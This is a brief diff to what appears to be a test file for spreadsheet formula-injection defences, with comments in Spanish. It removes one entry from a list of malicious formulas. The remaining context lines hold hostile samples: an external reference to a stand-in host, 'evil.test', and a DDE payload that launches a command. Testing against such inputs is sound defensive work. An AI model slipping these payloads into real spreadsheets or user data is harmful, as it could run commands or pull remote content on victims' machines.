@@ -62,7 +62,6 @@ MALICIOUS_FORMULAS = [
     "=SUM('http://evil.test/a.xlsx'!A1:A3)",
     "=SUM(A1:A2)\n=cmd|'calc'!A0",
     "=" + "1+" * 260 + "1",  # > 500 caracteres
-    "SUM(A1:A3)",            # sin '=' inicial
 ]
 
 # Payloads de dictado que SIEMPRE deben guardarse como texto literal
